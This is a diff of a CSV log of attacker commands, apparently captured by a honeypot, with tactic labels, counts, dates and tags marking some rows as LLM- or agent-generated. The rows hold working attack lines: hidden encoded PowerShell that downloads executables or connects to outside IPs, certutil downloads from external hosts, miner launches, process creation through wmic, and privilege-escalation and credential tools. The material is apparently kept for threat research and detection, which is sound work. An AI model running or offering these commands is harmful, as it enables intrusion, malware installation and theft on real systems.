 echo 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 …,other,5,3,2026-12-27,2026-12-27,canned
 powershell -NoProfile -EncodedCommand JABkAGUAPQBOAGUAdwAtAE8AYgBqAGUAYwB0ACAAUwB5AHMAdABlAG0ALgBEAGkAcgBlAGMAdABvAHIAeQBTAGUAcgB2AGkAYwBlAHMALgBEAGkAcgBlAGMAdABvAHIAeQBFAG4AdAByAHkAKAAnAEwARABBAFAAOgAvAC8AZABlAG4ALQBkAGMALQAwADEALgBoAGEAcgBiAG,other,5,1,2026-12-27,2026-12-27,canned
-powershell -nop -w hidden -enc WwBOAGUAdAAuAFMAZQByAHYAaQBjAGUAUABvAGkAbgB0AE0AYQBuAGEAZwBlAHIAXQA6ADoAUwBlAGMAdQByAGkAdAB5AFAAcgBvAHQAbwBjAG8AbAA9AFsATgBlAHQALgBTAGUAYwB1AHIAaQB0AHkAUAByAG8AdABvAGMAbwBsAFQAeQBwAGUAXQA6ADoAVABsAHMAMQAyADsAJABFAHIAcgBvAHIAQQBjAHQAaQBvAG4AUAByAGUAZgBlAHIAZQBuAGMAZQA9ACcAUwBpAGwAZQBuAHQAbAB5AEMAbwBuAHQAaQBuAHUAZQAnADsAJAB3AD0ATgBlAHcALQBPAGIAagBlAGMAdAAgAE4AZQB0AC4AVwBlAGIAQwBsAGkAZQBuAHQAOwAkAHcALgBEAG8AdwBuAGwAbwBhAGQARgBpAGwAZQAoACcAaAB0AHQAcABzADoALwAvAGQAYQByAGsALQBkAG8AcwAtAGMAaABhAG4ALQB2AGkAcgBnAGkAbgBpAGEALgB0AHIAeQBjAGwAbwB1AGQAZgBsAGEAcgBlAC4AYwBvAG0ALwBmAC8AcwBpAGgAbwBzAHQAXwBpAHMAbwAuAGUAeABlACcALAAnAEMAOgAvAFAA,other,5,1,2026-12-28,2026-12-28,canned
+powershell -nop -w hidden -enc JABtAD0AMAA7ACQAYwA9AE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFMAbwBjAGsAZQB0AHMALgBUAGMAcABDAGwAaQBlAG4AdAA7AHQAcgB5AHsAJABhAD0AJABjAC4AQgBlAGcAaQBuAEMAbwBuAG4AZQBjAHQAKAAnADIALgAyADcALgAxADIALgA4ADYAJwAsADQANAAzACwAJABuAHUAbABsACwAJABuAHUAbABsACkAOwBpAGYAKAAkAGEALgBBAHMAeQBuAGMAVwBhAGkAdABIAGEAbgBkAGwAZQAuAFcAYQBpAHQATwBuAGUAKAAzADAAMAAwACkAKQB7ACQAbQA9ADEAfQB9AGMAYQB0AGMAaAB7AH0AOwAkAGMALgBDAGwAbwBzAGUAKAApADsAaQBmACgAJABtACAALQBlAHEAIAAwACkAewB0AHIAeQB7ACQAYwA9AE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFMAbwBjAGsAZQB0AHMALgBUAGMAcABDAGwAaQBlAG4AdAA7ACQAYQA9ACQAYwAuAEIAZQBnAGkAbgBDAG8AbgBuAGUAYwB0ACgAJwAyAC4AMgA3AC4AMQAyAC4AOAA2ACcALAA4ADAALAAkAG4AdQBsAGwALAAkAG4AdQBsAGwAKQA7AGkAZgAoACQAYQAuAEEAcwB5AG4AYwBXAGEAaQB0AEgAYQBuAGQAbABlAC4AVwBhAGkAdABPAG4AZQAoADMAMAAwADAAKQApAHsAJABtAD0AMQB9ADsAJABjAC4AQwBsAG8AcwBlACgAKQB9AGMAYQB0AGMAaAB7AH0AfQA7AGkAZgAoACQAbQAgAC0AZQBxACAAMAApAHsAdAByAHkAewAkAGMAPQBOAGUAdwAtAE8AYgBqAGUAYwB0ACAATgBlAHQALgBTAG8AYwBrAGUAdABzAC4AVABjAHAAQwBsAGkAZQBuAHQAOwAkAGEAPQAkAGMALgBCAGUAZwBpAG4AQwBvAG4AbgBlAGMAdAAoACcAMgAuADIANwAuADEAMgAuADgANgAnACwAOAAwADkAMAAsACQAbgB1AGwAbAAsACQAbgB1AGwAbAApADsAaQBmACgAJABhAC4AQQBzAHkAbgBjAFcAYQBpAHQASABhAG4AZABsAGUALgBXAGEAaQB0AE8AbgBlACgAMwAwADAAMAApACkAewAkAG0A,other,5,1,2026-12-28,2026-12-29,canned
 "reg query ""HKLM\SYSTEM\CurrentControlSet\Control\ProductOptions"" /v ProductType & echo --- & echo %LOGONSERVER% & echo --- & echo %USERDOMAIN%",discovery,5,1,2026-12-24,2026-12-24,canned
 "reg query ""HKLM\SYSTEM\CurrentControlSet\Services\CLFS\Authentication"" /v Mode",discovery,5,1,2026-12-24,2026-12-24,llm
 type C:\Windows\Temp\hex2.txt,other,5,1,2026-12-28,2026-12-28,canned
@@ -1126,6 +1127,7 @@ whoami 2>&1,discovery,4,1,2026-12-18,2026-12-19,canned
 "(powershell -ep bypass -e JAByAD0AWwBSAGUAZgBsAGUAYwB0AGkAbwBuAC4AQQBzAHMAZQBtAGIAbAB5AF0AOgA6AEwAbwBhAGQAKAAoAGkAdwByACAALQB1AHMAZQBiACAAaAB0AHQAcAA6AC8ALwAyADAAOQAuADkAOQAuADEAOAA1AC4AMQAxADoAOAA0ADQAMwAvAHEANAB3ADcAZQA5AHIAMgAvAGgAIAAtAEgAZQBhAGQAZQByAHMAIABAAHsAWAA9ACcAOQAnAH0AKQAuAEMAbwBuAHQAZQBuAHQAKQA7ACQAcgAuAEcAZQB0AFQAeQBwAGUAKAAnAEgAYQByAGQAJwApAC4ARwBlAHQATQBlAHQAaABvAGQAKAAnAFIAdQBuACcAKQAuAEkAbgB2AG8AawBlACgAJABuAHUAbABsACwAQAAoACkAKQA=) > ""%TEMP%\o"" 2> ""%TEMP%\e"" & echo",other,3,1,2026-12-24,2026-12-26,canned
 (type C:\ProgramData\w\pc_stage.log 2>nul & echo E0F) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o,other,3,1,2026-12-14,2026-12-14,canned
 (whoami /priv) > %TEMP%\kh_o<id> 2> %TEMP%\kh_e<id> & echo KH-END>>%TEMP%\kh_o<id>,discovery,3,1,2026-12-16,2026-12-16,canned
+C:\ProgramData\sihost.exe,other,3,1,2026-12-28,2026-12-29,canned
 C:\Windows\Temp\natadm.exe,other,3,1,2026-12-28,2026-12-28,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w05f02.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,3,1,2026-12-25,2026-12-25,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w06466.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,3,1,2026-12-26,2026-12-26,canned
@@ -1265,6 +1267,7 @@ C:\Windows\Temp\natadm.exe,other,3,1,2026-12-28,2026-12-28,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\wfaf32.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,3,1,2026-12-26,2026-12-26,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\wff5b9.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,3,1,2026-12-24,2026-12-24,canned
 certutil -hashfile C:\Windows\TEMP\mkv4_lpe.exe SHA256,download,3,1,2026-12-28,2026-12-28,canned
+certutil -urlcache -split -f https://dark-dos-chan-virginia.trycloudflare.com/f/sihost_iso.exe C:\ProgramData\sihost.exe,download,3,1,2026-12-28,2026-12-29,canned
 cmd,other,3,1,2026-12-27,2026-12-27,canned
 cmd /c >>C:\Windows\Temp\mn.b64 echo AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA,other,3,1,2026-12-28,2026-12-28,canned
 del /q C:\Windows\Temp\gp.b64,other,3,1,2026-12-27,2026-12-27,canned
@@ -1341,7 +1344,6 @@ powershell -NoProfile -EncodedCommand JABFAHIAcgBvAHIAQQBjAHQAaQBvAG4AUAByAGUAZg
 powershell -NoProfile -EncodedCommand JABFAHIAcgBvAHIAQQBjAHQAaQBvAG4AUAByAGUAZgBlAHIAZQBuAGMAZQA9ACcAQwBvAG4AdABpAG4AdQBlACcACgBmAG8AcgBlAGEAYwBoACgAJABpAHQAIABpAG4AIABAACgAQAAoACcAaAB0AHQAcAA6AC8ALwBkAGUAbgAtAHYAYgByAC0AMAAxADoAOQAzADkAMgAvAC,other,3,1,2026-12-28,2026-12-28,canned
 powershell -NoProfile -EncodedCommand JABiAD0AWwBDAG8AbgB2AGUAcgB0AF0AOgA6AEYAcgBvAG0AQgBhAHMAZQA2ADQAUwB0AHIAaQBuAGcAKAAnAFAAQwBWAEEASQBGAEIAaABaADIAVQBnAFQARwBGAHUAWgAzAFYAaABaADIAVQA5AEkAawBNAGoASQBpAEEAbABQAGcAbwA4AEoAVQBBAGcAUwBXADEAdwBiAD,other,3,1,2026-12-27,2026-12-27,canned
 powershell -NoProfile -EncodedCommand dAByAHkAIAB7AAoAIAAgACQAYwA9AE4AZQB3AC0ATwBiAGoAZQBjAHQAIABTAHkAcwB0AGUAbQAuAE4AZQB0AC4AUwBvAGMAawBlAHQAcwAuAFQAYwBwAEMAbABpAGUAbgB0AAoAIAAgACQAYwAuAEMAbwBuAG4AZQBjAHQAKAAnADEAMgA3AC4AMAAuADAALgAxACcALAA4AD,other,3,1,2026-12-27,2026-12-27,canned
-powershell -nop -w hidden -enc JABtAD0AMAA7ACQAYwA9AE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFMAbwBjAGsAZQB0AHMALgBUAGMAcABDAGwAaQBlAG4AdAA7AHQAcgB5AHsAJABhAD0AJABjAC4AQgBlAGcAaQBuAEMAbwBuAG4AZQBjAHQAKAAnADIALgAyADcALgAxADIALgA4ADYAJwAsADQANAAzACwAJABuAHUAbABsACwAJABuAHUAbABsACkAOwBpAGYAKAAkAGEALgBBAHMAeQBuAGMAVwBhAGkAdABIAGEAbgBkAGwAZQAuAFcAYQBpAHQATwBuAGUAKAAzADAAMAAwACkAKQB7ACQAbQA9ADEAfQB9AGMAYQB0AGMAaAB7AH0AOwAkAGMALgBDAGwAbwBzAGUAKAApADsAaQBmACgAJABtACAALQBlAHEAIAAwACkAewB0AHIAeQB7ACQAYwA9AE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFMAbwBjAGsAZQB0AHMALgBUAGMAcABDAGwAaQBlAG4AdAA7ACQAYQA9ACQAYwAuAEIAZQBnAGkAbgBDAG8AbgBuAGUAYwB0ACgAJwAyAC4AMgA3AC4AMQAyAC4AOAA2ACcALAA4ADAALAAkAG4AdQBsAGwALAAkAG4AdQBsAGwAKQA7AGkAZgAoACQAYQAuAEEAcwB5AG4AYwBXAGEAaQB0AEgAYQBuAGQAbABlAC4AVwBhAGkAdABPAG4AZQAoADMAMAAwADAAKQApAHsAJABtAD0AMQB9ADsAJABjAC4AQwBsAG8AcwBlACgAKQB9AGMAYQB0AGMAaAB7AH0AfQA7AGkAZgAoACQAbQAgAC0AZQBxACAAMAApAHsAdAByAHkAewAkAGMAPQBOAGUAdwAtAE8AYgBqAGUAYwB0ACAATgBlAHQALgBTAG8AYwBrAGUAdABzAC4AVABjAHAAQwBsAGkAZQBuAHQAOwAkAGEAPQAkAGMALgBCAGUAZwBpAG4AQwBvAG4AbgBlAGMAdAAoACcAMgAuADIANwAuADEAMgAuADgANgAnACwAOAAwADkAMAAsACQAbgB1AGwAbAAsACQAbgB1AGwAbAApADsAaQBmACgAJABhAC4AQQBzAHkAbgBjAFcAYQBpAHQASABhAG4AZABsAGUALgBXAGEAaQB0AE8AbgBlACgAMwAwADAAMAApACkAewAkAG0A,other,3,1,2026-12-28,2026-12-28,canned
 "reg query ""HKLM\SYSTEM\CurrentControlSet\Services\CLFS"" /s /v Mode",discovery,3,1,2026-12-24,2026-12-24,llm
 "reg query ""HKLM\SYSTEM\CurrentControlSet\Services\CLFS\Authentication""",discovery,3,1,2026-12-24,2026-12-24,llm
 "sqlcmd -S <honeypot> -U sa -P P@ssw0rd -Q ""select value,value_in_use from sys.configurations where name='show advanced options'"" -h -1 -W",other,3,1,2026-12-28,2026-12-28,canned
@@ -1426,6 +1428,7 @@ type C:\Windows\Temp\sysjp.txt,other,3,1,2026-12-28,2026-12-28,canned
 "%SystemRoot%\System32\wbem\wmic.exe process call create ""cmd.exe /c %TEMP%\w84bff.cmd""",execution,2,1,2026-12-27,2026-12-27,canned
 "%SystemRoot%\System32\wbem\wmic.exe process call create ""cmd.exe /c %TEMP%\w85dbf.cmd""",execution,2,1,2026-12-27,2026-12-27,canned
 "%SystemRoot%\System32\wbem\wmic.exe process call create ""cmd.exe /c %TEMP%\w86a10.cmd""",execution,2,1,2026-12-27,2026-12-27,canned
+"%SystemRoot%\System32\wbem\wmic.exe process call create ""cmd.exe /c %TEMP%\w87cb4.cmd""",execution,2,1,2026-12-29,2026-12-29,canned
 "%SystemRoot%\System32\wbem\wmic.exe process call create ""cmd.exe /c %TEMP%\w8a307.cmd""",execution,2,1,2026-12-26,2026-12-26,llm
 "%SystemRoot%\System32\wbem\wmic.exe process call create ""cmd.exe /c %TEMP%\w8b43b.cmd""",execution,2,1,2026-12-28,2026-12-28,canned
 "%SystemRoot%\System32\wbem\wmic.exe process call create ""cmd.exe /c %TEMP%\w8bdfc.cmd""",execution,2,1,2026-12-26,2026-12-26,llm
@@ -7999,6 +8002,7 @@ taskkill /f /im w6f5e2.exe >nul 2>&1,other,2,1,2026-12-28,2026-12-28,canned
 taskkill /f /im w70f40.exe >nul 2>&1,other,2,1,2026-12-28,2026-12-28,canned
 taskkill /f /im w7736f.exe >nul 2>&1,other,2,1,2026-12-27,2026-12-27,canned
 taskkill /f /im w77de0.exe >nul 2>&1,other,2,1,2026-12-28,2026-12-28,canned
+taskkill /f /im w784a9.exe >nul 2>&1,other,2,1,2026-12-28,2026-12-29,canned
 taskkill /f /im w788da.exe >nul 2>&1,other,2,1,2026-12-28,2026-12-28,canned
 taskkill /f /im w7c7ae.exe >nul 2>&1,other,2,1,2026-12-28,2026-12-28,canned
 taskkill /f /im w84bff.exe >nul 2>&1,other,2,1,2026-12-27,2026-12-27,canned
@@ -8129,6 +8133,7 @@ whoami /groups,discovery,2,1,2026-12-27,2026-12-27,canned
 "%SystemRoot%\System32\wbem\wmic.exe process call create ""cmd.exe /c %TEMP%\w50bd6.cmd""",execution,1,1,2026-12-23,2026-12-23,llm
 "%SystemRoot%\System32\wbem\wmic.exe process call create ""cmd.exe /c %TEMP%\w50faf.cmd""",execution,1,1,2026-12-27,2026-12-27,canned
 "%SystemRoot%\System32\wbem\wmic.exe process call create ""cmd.exe /c %TEMP%\w53182.cmd""",execution,1,1,2026-12-28,2026-12-28,canned
+"%SystemRoot%\System32\wbem\wmic.exe process call create ""cmd.exe /c %TEMP%\w531bc.cmd""",execution,1,1,2026-12-29,2026-12-29,canned
 "%SystemRoot%\System32\wbem\wmic.exe process call create ""cmd.exe /c %TEMP%\w5622a.cmd""",execution,1,1,2026-12-28,2026-12-28,canned
 "%SystemRoot%\System32\wbem\wmic.exe process call create ""cmd.exe /c %TEMP%\w56f2a.cmd""",execution,1,1,2026-12-27,2026-12-27,canned
 "%SystemRoot%\System32\wbem\wmic.exe process call create ""cmd.exe /c %TEMP%\w584db.cmd""",execution,1,1,2026-12-28,2026-12-28,canned
@@ -8174,6 +8179,7 @@ whoami /groups,discovery,2,1,2026-12-27,2026-12-27,canned
 "%SystemRoot%\System32\wbem\wmic.exe process call create ""cmd.exe /c %TEMP%\w95381.cmd""",execution,1,1,2026-12-28,2026-12-28,canned
 "%SystemRoot%\System32\wbem\wmic.exe process call create ""cmd.exe /c %TEMP%\w9769b.cmd""",execution,1,1,2026-12-27,2026-12-27,canned
 "%SystemRoot%\System32\wbem\wmic.exe process call create ""cmd.exe /c %TEMP%\w98b80.cmd""",execution,1,1,2026-12-27,2026-12-27,llm
+"%SystemRoot%\System32\wbem\wmic.exe process call create ""cmd.exe /c %TEMP%\w99373.cmd""",execution,1,1,2026-12-29,2026-12-29,canned
 "%SystemRoot%\System32\wbem\wmic.exe process call create ""cmd.exe /c %TEMP%\w9ead0.cmd""",execution,1,1,2026-12-27,2026-12-27,canned
 "%SystemRoot%\System32\wbem\wmic.exe process call create ""cmd.exe /c %TEMP%\w9f48e.cmd""",execution,1,1,2026-12-28,2026-12-28,canned
 "%SystemRoot%\System32\wbem\wmic.exe process call create ""cmd.exe /c %TEMP%\wa3bf4.cmd""",execution,1,1,2026-12-27,2026-12-27,canned
@@ -8508,7 +8514,6 @@ whoami /groups,discovery,2,1,2026-12-27,2026-12-27,canned
 /priv,other,1,1,2026-12-27,2026-12-27,canned
 C:/Users/Public/PrintSpoofer64.exe -h,other,1,1,2026-12-27,2026-12-27,canned
 C:/Users/Public/Rubeus2.exe /?,other,1,1,2026-12-27,2026-12-27,agent
-C:\ProgramData\sihost.exe,other,1,1,2026-12-28,2026-12-28,canned
 C:\Users\Public\Certify.exe find /quiet,other,1,1,2026-12-27,2026-12-27,agent
 C:\Users\Public\Rubeus.exe,other,1,1,2026-12-27,2026-12-27,agent
 C:\Users\Public\h2.exe ARGX,other,1,1,2026-12-27,2026-12-27,canned
@@ -8718,6 +8723,7 @@ attrib C:\inetpub\wwwroot\web.config,credential access,1,1,2026-12-28,2026-12-28
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w50faf.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-27,2026-12-27,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w51361.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-23,2026-12-23,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w53182.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-28,2026-12-28,canned
+"cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w531bc.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-29,2026-12-29,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w53d29.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-28,2026-12-28,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w5622a.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-28,2026-12-28,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w56b40.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-28,2026-12-28,canned
@@ -8772,6 +8778,7 @@ attrib C:\inetpub\wwwroot\web.config,credential access,1,1,2026-12-28,2026-12-28
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w85dbf.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-27,2026-12-27,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w867ad.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-26,2026-12-26,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w86a10.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-27,2026-12-27,canned
+"cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w87cb4.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-29,2026-12-29,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w8849a.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-27,2026-12-27,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w887a5.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-26,2026-12-26,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w8a307.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-26,2026-12-26,canned
@@ -8787,6 +8794,7 @@ attrib C:\inetpub\wwwroot\web.config,credential access,1,1,2026-12-28,2026-12-28
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w95381.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-28,2026-12-28,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w9769b.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-27,2026-12-27,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w98b80.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-27,2026-12-27,canned
+"cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w99373.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-29,2026-12-29,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w9a72b.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-28,2026-12-28,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w9ead0.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-27,2026-12-27,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w9f48e.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-28,2026-12-28,canned
@@ -8941,7 +8949,6 @@ certutil -urlcache -split -f http://211.37.175.23/images/SyncHost.exe C:\Windows
 certutil -urlcache -split -f https://13.192.62.66/images/SyncHost.exe C:\Windows\Temp\_dl.tmp,download,1,1,2026-12-25,2026-12-25,canned
 certutil -urlcache -split -f https://49.249.195.51/images/SyncHost.exe C:\Windows\Temp\_dl.tmp,download,1,1,2026-12-25,2026-12-25,canned
 certutil -urlcache -split -f https://88.119.188.6/images/SyncHost.exe C:\Windows\Temp\_dl.tmp,download,1,1,2026-12-25,2026-12-25,canned
-certutil -urlcache -split -f https://dark-dos-chan-virginia.trycloudflare.com/f/sihost_iso.exe C:\ProgramData\sihost.exe,download,1,1,2026-12-28,2026-12-28,canned
 certutil -urlcache -split -f https://files.catbox.moe/70vb28.dat \za07fa.aspx,download,1,1,2026-12-23,2026-12-23,canned
 certutil -urlcache -split -f https://github.com/ohpe/juicy-potato/releases/download/v0.1/JuicyPotato.exe C:\Windows\Temp\jpgh.exe,download,1,1,2026-12-28,2026-12-28,canned
